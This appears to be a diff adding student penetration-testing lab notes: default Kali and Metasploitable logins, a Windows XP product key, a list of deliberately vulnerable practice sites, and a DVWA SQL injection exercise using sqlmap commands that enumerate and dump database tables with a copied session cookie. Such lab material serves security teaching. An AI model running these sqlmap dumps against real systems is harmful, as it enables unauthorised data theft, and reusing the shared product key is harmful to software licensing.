@@ -1,0 +1,77 @@
+Kali Credentials
+
+Username - kali
+Password - kali
+
+Metasploitable Credentials
+
+Username - msfadmin
+Password - msfadmin
+
+Windows XP Product Key
+T7C4Q-47VGM-R7J6B-VPJ84-JPJ93
+
+
+List of Demo websites of security testing purpose
+The following websites can be used for learning and pen testing web applications. These websites are vulnerable and can be used for security training purpose.
+http://demo.testfire.net
+http://testfire.net
+http://testphp.vulnweb.com
+http://testasp.vulnweb.com
+http://testaspnet.vulnweb.com
+http://zero.webappsecurity.com
+http://crackme.cenzic.com
+http://www.webscantest.com
+http://scanme.nmap.org/
+https://pentest-ground.com/
+Websites which can be used for Penetration testing
+Banking Website
+https://demo.testfire.net/login.jsp
+Ecommerce Website
+https://juice-shop.herokuapp.com/#/login
+Vulnerable Site for testing different attacks
+http://<your-metasploitable-ip>/mutillidae
+http://<your-metasploitable-ip>/dvwa
+More Vulnerable Test Websites
+http://www.vulnweb.com/
+http://testphp.vulnweb.com/
+WP Website to run WPScan
+https://localwp.com
+https://wpdemo.net
+
+
+Prac 8:injecting Code in Data Driven Applications: SQL Injection
+
+Part A: Browser Setup (DVWA)
+
+1 Open Firefox on Kali and go to [http://192.168.1.5/dvwa/](http://192.168.1.5/dvwa/).  
+
+2 Log in with:
+
+Username: admin
+
+Password: password
+
+3. Click DVWA Security on the left menu → select low from the dropdown → click Submit.
+
+4. Click SQL Injection on the left menu → type 1 in the User ID box → click Submit.
+Important: You must submit 1 first so the browser address bar updates to the full vulnerable URL:
+[http://192.168.1.5/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit](http://192.168.1.5/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit)
+
+
+5.Right-click anywhere on the page → click Inspect → open the Storage tab → expand Cookies → click [http://192.168.1.5](http://192.168.1.5) → copy the Value of PHPSESSID (e.g., a1b2c3d4e5f6...).
+
+
+
+Part B: SQLmap Commands (Terminal)
+Replace <YOUR_PHPSESSID> in each command below with the exact cookie value you copied (keep the quotes and ; security=low intact):
+
+Step 6 — List All Databases (--dbs):
+
+
+sqlmap -u "http://192.168.1.5/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=<YOUR_PHPSESSID>; security=low" --dbs --batch
+
+sqlmap -u "http://192.168.1.5/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=<YOUR_PHPSESSID>; security=low" -D dvwa --tables --batch
+
+
+sqlmap -u "http://192.168.1.5/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=<YOUR_PHPSESSID>; security=low" -D dvwa -T guestbook --dump --batch
